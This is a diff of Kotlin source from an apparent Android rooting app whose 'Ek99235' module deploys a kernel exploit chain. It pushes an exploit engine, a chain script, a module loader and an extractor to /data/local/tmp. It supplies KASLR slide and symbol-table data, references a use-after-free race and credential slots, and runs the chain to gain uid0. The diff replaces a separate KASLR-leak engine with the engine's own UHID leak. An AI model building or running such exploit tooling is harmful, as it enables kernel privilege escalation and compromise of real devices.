@@ -22,16 +22,14 @@ internal object Ek99235 {
     const val DIR = "/data/local/tmp/ek99235"
     private const val ENGINE_ASSET = "payload/ek99235/ek99235"
     private const val CHAIN_ASSET = "payload/ek99235/ek99235_chain.sh"
-    // 拆出来的独立小工具 LTO 布局变、UAF 竞态漂移读不出 report 3，故改回完整引擎。
-    private const val KASLR_ENGINE_ASSET = "payload/ek53361/EK-53361"
 
     private const val SCRIPT = "$DIR/ek99235_chain.sh"
     private const val HARNESS = "$DIR/ek99235"
     private const val PROF = "$DIR/ek99235.profile"
-    private const val KASLR_ENGINE = "$DIR/EK-53361"
-    private const val KASLR_PROF = "$DIR/kaslrleak.profile"
     private const val LOADER_ASSET = "payload/ek-loader/ek-loader"
     private const val LOADER = "$DIR/ek-loader"
+    private const val EXTRACTKO_ASSET = "payload/ek-extractko/ek-extractko"
+    private const val EXTRACTKO = "$DIR/ek-extractko"
     private const val DEADLINE_SEC = 1800L
     private const val EOF = "<<ek99235-eof>>"
 
@@ -58,16 +56,12 @@ internal object Ek99235 {
             ?: return Outcome(false, "EK99235_NO_ENGINE", "apk 里缺少 $ENGINE_ASSET")
         val chain = asset(ctx, CHAIN_ASSET)
             ?: return Outcome(false, "EK99235_NO_SCRIPT", "apk 里缺少 $CHAIN_ASSET")
-        // 9.7xx: 手动 slideHex 时脚本整段 kaslrleak 都不跑（ek99235_chain.sh 只在 SLIDE 为空时
-        // 才读 $D/EK-53361 与 kaslrleak.profile），所以引擎二进制不必加载、更不必下发。
         val manualSlide = !slideHex.isNullOrBlank()
         val mode = if (loaderMode == "kopatch") "kopatch" else "lateload"
-        val ekLoader: ByteArray? = if (mode == "kopatch") {
-            asset(ctx, LOADER_ASSET) ?: return Outcome(false, "EK99235_NO_LOADER", "apk 里缺少 $LOADER_ASSET")
-        } else null
-        val kaslrEngine: ByteArray? = if (manualSlide && mode != "kopatch") null else
-            asset(ctx, KASLR_ENGINE_ASSET)
-                ?: return Outcome(false, "EK99235_NO_KASLR", "apk 里缺少 $KASLR_ENGINE_ASSET")
+        val ekLoader: ByteArray? = asset(ctx, LOADER_ASSET)
+            ?: return Outcome(false, "EK99235_NO_LOADER", "apk 里缺少 $LOADER_ASSET")
+        val extractor = asset(ctx, EXTRACTKO_ASSET)
+            ?: return Outcome(false, "EK99235_NO_EXTRACTOR", "apk 里缺少 $EXTRACTKO_ASSET")
 
         // 表内用随包 profile；表外必须同时有本机 kallsyms 和标定 BTF 的布局 sidecar，不再套旧默认偏移。
         val hit = Ek99235Table.forKernel(kernel)
@@ -96,38 +90,11 @@ internal object Ek99235 {
         }
         val tok = hit?.token ?: Ek99235Table.tokenOf(kernel) ?: "local"
 
-        //   1) 调用者手动 slideHex；
-        //   2) 随包同 token 的 53361 KASLR profile；
-        //   3) 本机 kallsyms 锻造 53361 kaslr profile（表内表外都先尝试）。
-        // 三者都没有就快速失败：不下发、不建目录、不启动 harness，绝不落回 SLIDE=auto。
-        val ekHit = Ek53361Table.ENTRIES.firstOrNull { it.token == tok }
-        val kmi0 = Ek53361Table.kmiOf(kernel)
-        // 手动 slide 时两条来源都用不上：asset 解析与 forge53361（重 CPU 的 BTF/符号锻造）整段跳过。
-        val bundledKaslr: ByteArray? =
-            if (!manualSlide && ekHit != null) asset(ctx, Ek53361Table.assetPath(ekHit)) else null
-        val localKaslr: ByteArray? = if (!manualSlide && bundledKaslr == null && localKs != null) {
-            EkProfileForge.forge53361(ctx, kernel, kmi0, localKs)?.toByteArray(Charsets.UTF_8)
-        } else null
-        val kaslrProf: ByteArray? = bundledKaslr ?: localKaslr
-        val gate = kaslrGate(
-            kernel = kernel, tok = tok, hit = hit,
-            manualSlide = manualSlide,
-            bundledKaslr = bundledKaslr != null,
-            localForgeSucceeded = localKaslr != null,
-            localCalibrated = localKs != null,
-        )
-        if (gate != null) return gate
         log(
             if (hit != null) "· ek99235: 内核 $kernel → $tok（release ${hit.release}，${Ek99235Table.supportLabel(hit.support)}）"
             else "· ek99235: 内核 $kernel 不在内置表 · 本机标定现场生成 7 链接 + 58 结构键（47 布局字段 + 9 cred 身份槽 + tpf_stride + cred_off）",
         )
-        log(
-            "· ek99235: slide 来源 = " + when {
-                manualSlide -> "手动 slideHex"
-                bundledKaslr != null -> "随包 kaslr profile（ek53361 $tok）"
-                else -> "本机标定锻造 kaslr profile"
-            },
-        )
+        log("· ek99235: slide 来源 = " + if (manualSlide) "手动 slideHex" else "本引擎自有 UHID KASLR 泄漏（仅全表链接地址）")
 
         //   目录里躺着上一轮留下的东西（`chmod: chmod 'slide' to 0777: Operation not permitted`），
         //   递归一碰到它就整条 rc=1 ⇒ 被当成「建不了目录」直接 EK99235_NO_DIR 早退，一个字节都没推。
@@ -156,36 +123,28 @@ internal object Ek99235 {
             Triple(PROF, prof, false),
             Triple(SCRIPT, chain, true),
         )
-        if (kaslrEngine != null) pushes.add(Triple(KASLR_ENGINE, kaslrEngine, true))
-        if (kaslrProf != null) pushes.add(Triple(KASLR_PROF, kaslrProf, false))
         if (ekLoader != null) pushes.add(Triple(LOADER, ekLoader, true))
-        // kopatch 必须在 uid0 前把符号表送到设备：ek-loader 读不到被 kptr_restrict 掩掉的 /proc/kallsyms。
-        // 表来自共用目录 EkKsyms.ASSET_DIR，本机标定过就优先用本机那份。
-        var symsPath: String? = null
-        if (mode == "kopatch") {
-            val ks = EkKsyms.resolve(ctx, kernel, tok, localKs)
-            if (ks != null) {
-                val kp = "$DIR/ksyms/" + EkKsyms.fileName(tok)
-                pushes.add(Triple(kp, ks, false))
-                symsPath = kp
-                log("· ek99235: 符号表 " + ks.size + " B -> " + kp + "（kopatch 绑定 ko）")
-            } else {
-                log("! ek99235: 没有 " + tok + " 的共用符号表，kopatch 会因缺符号失败；先标定本机或切 lateload")
-            }
-        }
+        pushes.add(Triple(EXTRACTKO, extractor, true))
+        // 两条路径都在 uid0 前送全符号表：kopatch 绑 ko，本引擎自有 UHID 泄漏与
+        // sigclear 也只用这张链接地址全表；装载器仅做最终参数验证。
+        val ks = EkKsyms.resolve(ctx, kernel, tok, localKs)
+            ?: return Outcome(false, "EK99235_NO_SYMS", "apk/标定里没有 $tok 的全符号表")
+        val symsPath = "$DIR/ksyms/" + EkKsyms.fileName(tok)
+        pushes.add(Triple(symsPath, ks, false))
+        log("· ek99235: 全符号表 " + ks.size + " B -> " + symsPath + "（绑定 / 装载器清零共用）")
         val ens = Shell.ensureFiles(pushes)
         if (ens.rc != 0) return Outcome(false, "EK99235_PUSH_FAILED", ens.why)
         if (ens.pushed == 0) log("· ek99235: 复用设备上已有的 " + ens.skipped + " 个文件（字节一致，未重推）")
         log("✓ 就位：" + pushes.size + " 个文件（" + DIR + "，本轮新推 " + ens.pushed + "）")
 
-        // 手动 slideHex 走 EK99235_SLIDE 环境变量；否则脚本用已就位的随包/锻造 kaslr profile 跑 kaslrleak。
+        // 手动 slideHex 走 EK99235_SLIDE 环境变量；否则脚本调用本引擎内置的 UHID 泄漏。
         // 内核号由 App 直接给出，省掉脚本里 uname -r 的两次 fork（脚本只在缺省时才问）。
         // 这里原先只发 EK99235_RELEASE，等于内核号从来没送到，procfs 受限机型必 exit 78。
         // 过渡期两个都发：老脚本读 EK99235_RELEASE 也不会因此变空。
         val releaseEnv = "CVE99235_RELEASE=" + shellWord(kernel) +
             " EK99235_RELEASE=" + shellWord(kernel) + " "
         val slideEnv = if (manualSlide) releaseEnv + "EK99235_SLIDE=" + shellWord(slideHex) + " " else releaseEnv
-        val symsEnv = if (symsPath != null) "EXTRACTKIT_SYMS=" + shellWord(symsPath) + " " else ""
+        val symsEnv = "EXTRACTKIT_SYMS=" + shellWord(symsPath) + " "
         onPhase?.invoke(RunPhase.EXEC)
         val session = Shell.stream(slideEnv + symsEnv + "EK99235_MGR=" + shellWord(managerPkg) + " EK99235_LOADER=" + mode + " sh $SCRIPT", tracked = true)
             ?: return Outcome(false, "EK99235_NO_SHELL", Shell.error() ?: "UserService 未连接")
@@ -272,37 +231,6 @@ internal object Ek99235 {
             stage,
             detail,
             verify = (listOf("EK99235_MGR=" + layers.mgrState) + notes.toString().lines().filter { it.startsWith("EK99235_") }).takeLast(12),
-        )
-    }
-
-    /**
-     * 纯函数 KASLR 前置门：[run] 在 deploy / mkdir / push / stream 之前调用。
-     * 返回 null 表示放行（手动 slide、随包 kaslr profile、或本机锻造 kaslr profile 成功）；
-     * 返回 Outcome 即 EK99235_NO_KASLR 快速失败（detail 带 kernel/token 与补救路径）。
-     */
-    internal fun kaslrGate(
-        kernel: String,
-        tok: String,
-        hit: Ek99235Table.Entry?,
-        manualSlide: Boolean,
-        bundledKaslr: Boolean,
-        localForgeSucceeded: Boolean,
-        localCalibrated: Boolean,
-    ): Outcome? {
-        if (manualSlide || bundledKaslr || localForgeSucceeded) return null
-        val why = when {
-            hit != null && !hit.bundledKaslr -> "该内置条目没有随包 53361 KASLR profile（kernel 有 99235 profile）"
-            hit != null -> "随包 53361 KASLR profile 读不出"
-            localCalibrated -> "本机 kallsyms 无法锻造 53361 kaslr profile（缺 worker 锚点符号或 KMI 模板）"
-            else -> "内核不在内置表且本机未标定，无法生成 99235/kaslr profile"
-        }
-        return Outcome(
-            false, "EK99235_NO_KASLR",
-            "EK99235_NO_KASLR kernel=$kernel token=$tok：$why。" +
-                "slide 无来源，未下发文件、未启动 harness（不再回落 SLIDE=auto）。" +
-                "需要先在「标定」导入本机镜像做本地标定（kallsyms+BTF 锻造 kaslr profile" +
-                (if (hit != null) "；99235 profile 已内置，只缺 kaslr profile" else "；同时锻造 99235 profile") +
-                "），或手动传入 slide（slideHex）覆盖。",
         )
     }
 
